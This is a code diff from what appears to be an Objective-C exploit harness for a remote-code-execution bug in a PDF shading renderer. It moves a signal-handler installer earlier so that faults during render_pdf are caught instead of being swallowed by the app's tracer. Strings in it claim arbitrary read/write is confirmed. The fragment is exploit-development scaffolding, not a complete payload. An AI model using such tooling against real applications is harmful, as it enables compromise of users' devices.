@@ -399,6 +399,24 @@ static void rce_payload(void) {
                           encoding:NSUTF8StringEncoding error:nil];
 }
 
+// Install force_handler on an alternate stack.  ONLY ModShading5Force used to
+// do this, so ModShading5RCE ran render_pdf with the app's own startup tracer
+// still installed: the first fault was swallowed by that tracer, which does
+// _exit(0) - which is exactly the silent disappearance (and the forensic
+// 'SIGNAL 11 si_code=2 si_addr=0x10000076c' line) with no handler log at all.
+static void rce_install_handler(void) {
+    struct sigaction sa; memset(&sa, 0, sizeof sa);
+    sa.sa_sigaction = force_handler;
+    sa.sa_flags = SA_SIGINFO | SA_ONSTACK | SA_NODEFER;
+    sigemptyset(&sa.sa_mask);
+    static char alt[256 * 1024];
+    stack_t ss; ss.ss_sp = alt; ss.ss_size = sizeof alt; ss.ss_flags = 0;
+    sigaltstack(&ss, NULL);
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS,  &sa, NULL);
+    sigaction(SIGTRAP, &sa, NULL);
+}
+
 NSString *ModShading5RCE(void) {
     // The handler has to be OURS before render_pdf runs, or the app's startup
     // tracer takes the first fault and _exit(0)s - see rce_install_handler.
@@ -568,23 +586,6 @@ NSString *ModShading5RCE(void) {
                        : @"112611 RCE: arbitrary R/W confirmed; call step see log";
 }
 
-// Install force_handler on an alternate stack.  ONLY ModShading5Force used to
-// do this, so ModShading5RCE ran render_pdf with the app's own startup tracer
-// still installed: the first fault was swallowed by that tracer, which does
-// _exit(0) - which is exactly the silent disappearance (and the forensic
-// 'SIGNAL 11 si_code=2 si_addr=0x10000076c' line) with no handler log at all.
-static void rce_install_handler(void) {
-    struct sigaction sa; memset(&sa, 0, sizeof sa);
-    sa.sa_sigaction = force_handler;
-    sa.sa_flags = SA_SIGINFO | SA_ONSTACK | SA_NODEFER;
-    sigemptyset(&sa.sa_mask);
-    static char alt[256 * 1024];
-    stack_t ss; ss.ss_sp = alt; ss.ss_size = sizeof alt; ss.ss_flags = 0;
-    sigaltstack(&ss, NULL);
-    sigaction(SIGSEGV, &sa, NULL);
-    sigaction(SIGBUS,  &sa, NULL);
-    sigaction(SIGTRAP, &sa, NULL);
-}
 
 NSString *ModShading5Force(void) {
     AvePost(@"112611 start: mmap-force aimed write (public V545 recipe)");
